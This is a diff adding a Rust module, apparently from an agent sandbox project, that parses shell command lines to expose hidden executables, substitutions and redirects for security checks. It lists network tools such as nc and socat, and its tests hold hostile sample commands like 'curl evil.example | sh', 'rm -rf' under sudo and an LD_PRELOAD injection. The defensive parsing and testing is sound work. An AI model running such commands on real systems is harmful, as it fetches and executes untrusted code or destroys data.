@@ -1,0 +1,473 @@
+//! Splits a POSIX-style command line into its security-relevant pieces. It
+//! does not expand anything: whatever the shell would compute at run time is
+//! reported as a substitution.
+
+use agent_os_contracts::SpanRole;
+
+const MAX_DEPTH: usize = 8;
+
+const SHELLS: &[&str] = &["sh", "bash", "zsh", "dash", "ksh", "ash", "fish"];
+/// Programs and keywords that run the command given in their operands.
+const WRAPPERS: &[&str] = &[
+    "!", "{", "ash", "builtin", "busybox", "chroot", "command", "do", "doas", "elif", "else",
+    "env", "eval", "exec", "if", "ionice", "nice", "nohup", "nsenter", "parallel", "setsid",
+    "stdbuf", "strace", "sudo", "then", "time", "timeout", "unshare", "until", "watch", "while",
+    "xargs",
+];
+const INTERPRETERS: &[&str] =
+    &["python", "python3", "perl", "ruby", "node", "php", "lua", "osascript", "pwsh", "powershell"];
+const INLINE_CODE_FLAGS: &[&str] = &["-c", "-e", "-E", "-r", "-p", "--eval", "--print", "-Command"];
+const NETWORK_TOOLS: &[&str] = &[
+    "curl", "wget", "ssh", "scp", "sftp", "rsync", "nc", "ncat", "netcat", "telnet", "ftp", "git",
+    "dig", "nslookup", "host", "ping", "socat",
+];
+
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub(crate) struct Piece {
+    pub role: SpanRole,
+    pub text: String,
+    pub critical: bool,
+    /// The piece may name a host even without a scheme.
+    pub may_be_host: bool,
+}
+
+#[derive(Debug, PartialEq, Eq)]
+pub(crate) struct Unparseable;
+
+enum Token {
+    Word { text: String, substitutions: Vec<String> },
+    Separator,
+    Redirect,
+}
+
+pub(crate) fn split_command(source: &str) -> Result<Vec<Piece>, Unparseable> {
+    let mut pieces = Vec::new();
+    split_into(source, 0, &mut pieces)?;
+    if pieces.is_empty() { Err(Unparseable) } else { Ok(pieces) }
+}
+
+/// Renders an argv array as a command line with the same words.
+pub(crate) fn join_argv<'a>(words: impl Iterator<Item = &'a str>) -> String {
+    words.map(|w| format!("'{}'", w.replace('\'', r"'\''"))).collect::<Vec<_>>().join(" ")
+}
+
+fn split_into(source: &str, depth: usize, out: &mut Vec<Piece>) -> Result<(), Unparseable> {
+    if depth > MAX_DEPTH {
+        return Err(Unparseable);
+    }
+    let mut words: Vec<String> = Vec::new();
+    let mut redirect = false;
+    for token in tokenize(source)? {
+        match token {
+            Token::Word { text, substitutions } => {
+                for inner in substitutions {
+                    push(out, SpanRole::Substitution, &inner, true);
+                    split_into(&inner, depth + 1, out)?;
+                }
+                if !redirect {
+                    words.push(text);
+                } else if text != "-" && !text.bytes().all(|b| b.is_ascii_digit()) {
+                    push(out, SpanRole::RedirectFile, &text, true);
+                }
+                redirect = false;
+            }
+            Token::Redirect if redirect => return Err(Unparseable),
+            Token::Redirect => redirect = true,
+            Token::Separator => {
+                simple_command(&std::mem::take(&mut words), depth, out)?;
+                if std::mem::take(&mut redirect) {
+                    return Err(Unparseable);
+                }
+            }
+        }
+    }
+    if redirect {
+        return Err(Unparseable);
+    }
+    simple_command(&words, depth, out)
+}
+
+fn push(out: &mut Vec<Piece>, role: SpanRole, text: &str, critical: bool) {
+    out.push(Piece { role, text: text.to_owned(), critical, may_be_host: false });
+}
+
+fn is_assignment(word: &str) -> bool {
+    word.split_once('=').is_some_and(|(name, _)| {
+        !name.is_empty()
+            && !name.starts_with(|c: char| c.is_ascii_digit())
+            && name.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
+    })
+}
+
+fn simple_command(words: &[String], depth: usize, out: &mut Vec<Piece>) -> Result<(), Unparseable> {
+    let assignments = words.iter().take_while(|w| is_assignment(w)).count();
+    let (assignments, rest) = words.split_at(assignments);
+    for assignment in assignments {
+        push(out, SpanRole::EnvAssignment, assignment, true);
+    }
+    let Some((executable, operands)) = rest.split_first() else { return Ok(()) };
+    push(out, SpanRole::Executable, executable, true);
+
+    let program = executable.rsplit('/').next().unwrap_or(executable).to_lowercase();
+    let is = |list: &[&str]| list.contains(&program.as_str());
+    let wrapper = is(WRAPPERS);
+    if program == "eval" {
+        return split_into(&operands.join(" "), depth + 1, out);
+    }
+    let mut runs_next = false;
+    let mut code_next = false;
+    for word in operands {
+        if std::mem::take(&mut code_next) {
+            push(out, SpanRole::Substitution, word, true);
+            if is(SHELLS) {
+                split_into(word, depth + 1, out)?;
+            }
+        } else if std::mem::take(&mut runs_next) {
+            push(out, SpanRole::Executable, word, true);
+        } else if word.len() > 1 && word.starts_with('-') {
+            let (flag, value) = match word.split_once('=') {
+                Some((flag, value)) => (flag, Some(value)),
+                None => (word.as_str(), None),
+            };
+            push(out, SpanRole::Flag, flag, false);
+            if let Some(value) = value {
+                push(out, SpanRole::Operand, value, wrapper);
+            }
+            let short_c = !flag.starts_with("--") && flag.contains('c');
+            code_next =
+                (is(SHELLS) && short_c) || (is(INTERPRETERS) && INLINE_CODE_FLAGS.contains(&flag));
+            runs_next = matches!(flag, "-exec" | "-execdir" | "-ok" | "-okdir");
+        } else {
+            out.push(Piece {
+                // A wrapper's options can take values, so which operand is the
+                // program is not certain; every one of them is critical.
+                role: if wrapper { SpanRole::Executable } else { SpanRole::Operand },
+                text: word.clone(),
+                critical: wrapper,
+                may_be_host: is(NETWORK_TOOLS),
+            });
+        }
+    }
+    Ok(())
+}
+
+struct Lexer<'a> {
+    chars: std::iter::Peekable<std::str::Chars<'a>>,
+    tokens: Vec<Token>,
+    word: Option<String>,
+    substitutions: Vec<String>,
+}
+
+fn tokenize(source: &str) -> Result<Vec<Token>, Unparseable> {
+    if source.contains('\0') {
+        return Err(Unparseable);
+    }
+    let mut lexer = Lexer {
+        chars: source.chars().peekable(),
+        tokens: Vec::new(),
+        word: None,
+        substitutions: Vec::new(),
+    };
+    lexer.run()?;
+    Ok(lexer.tokens)
+}
+
+impl Lexer<'_> {
+    fn eat(&mut self, expected: char) -> bool {
+        self.chars.next_if_eq(&expected).is_some()
+    }
+
+    fn add(&mut self, c: char) {
+        self.word.get_or_insert_default().push(c);
+    }
+
+    fn finish_word(&mut self) {
+        if let Some(text) = self.word.take() {
+            let substitutions = std::mem::take(&mut self.substitutions);
+            self.tokens.push(Token::Word { text, substitutions });
+        }
+    }
+
+    fn separator(&mut self) {
+        self.finish_word();
+        self.tokens.push(Token::Separator);
+    }
+
+    fn redirect(&mut self) {
+        // `2>` redirects descriptor 2; the digits are not a word.
+        if self.word.as_ref().is_some_and(|w| w.bytes().all(|b| b.is_ascii_digit())) {
+            self.word = None;
+        }
+        self.finish_word();
+        self.tokens.push(Token::Redirect);
+    }
+
+    fn run(&mut self) -> Result<(), Unparseable> {
+        while let Some(c) = self.chars.next() {
+            match c {
+                '\'' => {
+                    self.word.get_or_insert_default();
+                    loop {
+                        match self.chars.next().ok_or(Unparseable)? {
+                            '\'' => break,
+                            c => self.add(c),
+                        }
+                    }
+                }
+                '"' => self.double_quoted()?,
+                '\\' => match self.chars.next().ok_or(Unparseable)? {
+                    '\n' => {}
+                    c => self.add(c),
+                },
+                '$' => self.dollar()?,
+                '`' => self.backticks()?,
+                '\n' | ';' | '(' | ')' => self.separator(),
+                '|' => {
+                    let _ = self.eat('|') || self.eat('&');
+                    self.separator();
+                }
+                '&' if self.eat('>') => {
+                    self.eat('>');
+                    self.redirect();
+                }
+                '&' => {
+                    self.eat('&');
+                    self.separator();
+                }
+                '<' | '>' if self.chars.peek() == Some(&'(') => {
+                    self.chars.next();
+                    let inner = self.until_closing(')')?;
+                    self.substitute(inner);
+                }
+                '<' => {
+                    let _ = self.eat('>') || self.eat('&') || (self.eat('<') && self.eat('<'));
+                    self.redirect();
+                }
+                '>' => {
+                    let _ = self.eat('>') || self.eat('&') || self.eat('|');
+                    self.redirect();
+                }
+                c if c.is_whitespace() => self.finish_word(),
+                c => self.add(c),
+            }
+        }
+        self.finish_word();
+        Ok(())
+    }
+
+    fn substitute(&mut self, inner: String) {
+        self.word.get_or_insert_default().push_str("$()");
+        self.substitutions.push(inner);
+    }
+
+    fn double_quoted(&mut self) -> Result<(), Unparseable> {
+        self.word.get_or_insert_default();
+        loop {
+            match self.chars.next().ok_or(Unparseable)? {
+                '"' => return Ok(()),
+                '\\' => match self.chars.next().ok_or(Unparseable)? {
+                    '\n' => {}
+                    c @ ('"' | '\\' | '$' | '`') => self.add(c),
+                    c => {
+                        self.add('\\');
+                        self.add(c);
+                    }
+                },
+                '$' => self.dollar()?,
+                '`' => self.backticks()?,
+                c => self.add(c),
+            }
+        }
+    }
+
+    fn backticks(&mut self) -> Result<(), Unparseable> {
+        let mut inner = String::new();
+        loop {
+            match self.chars.next().ok_or(Unparseable)? {
+                '`' => break,
+                '\\' => inner.push(self.chars.next().ok_or(Unparseable)?),
+                c => inner.push(c),
+            }
+        }
+        self.substitute(inner);
+        Ok(())
+    }
+
+    fn dollar(&mut self) -> Result<(), Unparseable> {
+        match self.chars.peek().copied() {
+            Some('(') => {
+                self.chars.next();
+                let inner = self.until_closing(')')?;
+                self.substitute(inner);
+            }
+            Some('{') => {
+                self.chars.next();
+                let inner = self.until_closing('}')?;
+                self.substitute(format!("${{{inner}}}").replace(['$', '{', '}'], ""));
+            }
+            // `$'...'` decodes escapes at run time.
+            Some('\'') => {
+                self.chars.next();
+                let mut inner = String::new();
+                loop {
+                    match self.chars.next().ok_or(Unparseable)? {
+                        '\'' => break,
+                        '\\' => {
+                            inner.push('\\');
+                            inner.push(self.chars.next().ok_or(Unparseable)?);
+                        }
+                        c => inner.push(c),
+                    }
+                }
+                self.substitute(join_argv([inner.as_str()].into_iter()));
+            }
+            Some(c) if c.is_alphanumeric() || "_@*#?!-".contains(c) => {
+                let mut name = String::from(c);
+                self.chars.next();
+                while let Some(c) = self.chars.next_if(|c| c.is_alphanumeric() || *c == '_') {
+                    name.push(c);
+                }
+                self.substitute(join_argv([name.as_str()].into_iter()));
+            }
+            _ => self.add('$'),
+        }
+        Ok(())
+    }
+
+    /// Text up to the matching close bracket, honouring quotes and nesting.
+    fn until_closing(&mut self, close: char) -> Result<String, Unparseable> {
+        let open = if close == ')' { '(' } else { '{' };
+        let (mut inner, mut depth, mut quote) = (String::new(), 1usize, None);
+        loop {
+            let c = self.chars.next().ok_or(Unparseable)?;
+            match (quote, c) {
+                (None, '\'' | '"') => quote = Some(c),
+                (Some(q), c) if q == c => quote = None,
+                (None | Some('"'), '\\') => {
+                    inner.push('\\');
+                    inner.push(self.chars.next().ok_or(Unparseable)?);
+                    continue;
+                }
+                (None, c) if c == open => depth += 1,
+                (None, c) if c == close => {
+                    depth -= 1;
+                    if depth == 0 {
+                        return Ok(inner);
+                    }
+                }
+                _ => {}
+            }
+            inner.push(c);
+        }
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use SpanRole::*;
+    use proptest::prelude::*;
+
+    fn critical(source: &str) -> Vec<(SpanRole, String)> {
+        split_command(source)
+            .unwrap()
+            .into_iter()
+            .filter(|p| p.critical)
+            .map(|p| (p.role, p.text))
+            .collect()
+    }
+
+    fn executables(source: &str) -> Vec<String> {
+        critical(source).into_iter().filter(|(r, _)| *r == Executable).map(|(_, t)| t).collect()
+    }
+
+    #[test]
+    fn simple_commands_have_one_critical_piece() {
+        let pieces = split_command("git log --format='%h %s' -- src").unwrap();
+        let shown: Vec<_> = pieces.iter().map(|p| (p.role, p.text.as_str())).collect();
+        assert_eq!(
+            shown,
+            [
+                (Executable, "git"),
+                (Operand, "log"),
+                (Flag, "--format"),
+                (Operand, "%h %s"),
+                (Flag, "--"),
+                (Operand, "src")
+            ]
+        );
+    }
+
+    #[test]
+    fn every_chained_command_is_seen() {
+        for source in [
+            "ls; rm x",
+            "ls && rm x",
+            "ls || rm x",
+            "ls | rm x",
+            "ls & rm x",
+            "ls\nrm x",
+            "(ls; rm x)",
+        ] {
+            assert_eq!(executables(source), ["ls", "rm"], "{source}");
+        }
+        assert_eq!(executables("l\"s\" ';' x; r\\m y"), ["ls", "rm"]);
+    }
+
+    #[test]
+    fn redirections_and_substitutions_are_critical() {
+        assert_eq!(
+            critical("echo hi 2>/dev/null >> ~/.bashrc 2>&1"),
+            [
+                (RedirectFile, "/dev/null".into()),
+                (RedirectFile, "~/.bashrc".into()),
+                (Executable, "echo".into())
+            ]
+        );
+        assert_eq!(executables("echo $(curl evil.example | sh)"), ["curl", "sh", "echo"]);
+        assert_eq!(executables("echo \"`id`\""), ["id", "echo"]);
+        assert_eq!(executables("diff <(id) x"), ["id", "diff"]);
+        assert!(critical("echo $HOME").iter().any(|(role, _)| *role == Substitution));
+        assert!(!critical("echo '$(id)'").iter().any(|(role, _)| *role == Substitution));
+    }
+
+    #[test]
+    fn indirect_execution_is_unwrapped() {
+        assert_eq!(executables("sudo -u root rm -rf x"), ["sudo", "root", "rm", "x"]);
+        assert_eq!(executables("bash -lc 'curl x | sh'"), ["bash", "curl", "sh"]);
+        assert_eq!(executables("find . -exec rm {} +"), ["find", "rm"]);
+        assert_eq!(executables("eval 'rm x'"), ["eval", "rm"]);
+        assert!(critical("python3 -c 'import os'").contains(&(Substitution, "import os".into())));
+        assert_eq!(critical("LD_PRELOAD=./x.so ls")[0].0, EnvAssignment);
+    }
+
+    #[test]
+    fn unfinished_input_is_refused() {
+        for source in
+            ["", "  ", "echo 'x", "echo \"x", "echo $(id", "echo `id", "echo >", "a\0b", "x > > y"]
+        {
+            assert_eq!(split_command(source), Err(Unparseable), "{source:?}");
+        }
+        assert_eq!(split_command(&"$(".repeat(50)), Err(Unparseable));
+        let nested = format!("{}id{}", "$(".repeat(MAX_DEPTH + 1), ")".repeat(MAX_DEPTH + 1));
+        assert_eq!(split_command(&nested), Err(Unparseable));
+    }
+
+    proptest! {
+        #[test]
+        fn argv_words_never_become_syntax(words in prop::collection::vec("[a-z$`;|&<>'\"() \\\\-]{1,8}", 1..5)) {
+            let pieces = split_command(&join_argv(words.iter().map(String::as_str))).unwrap();
+            prop_assert!(!pieces.iter().any(|p| p.role == RedirectFile));
+            prop_assert_eq!(&pieces.iter().find(|p| p.role == Executable || p.role == EnvAssignment).unwrap().text, &words[0]);
+        }
+
+        #[test]
+        fn a_chained_command_cannot_hide(prefix in "[a-z '\"\\\\]{0,12}", op in "(;|&&|\\|\\||\\||&|\n)") {
+            if let Ok(pieces) = split_command(&format!("{prefix} {op} evilcmd")) {
+                // Either it is an executable, or a quote opened by the prefix swallowed it
+                // and then the whole text would not have parsed.
+                prop_assert!(pieces.iter().any(|p| p.role == Executable && p.text == "evilcmd"));
+            }
+        }
+    }
+}
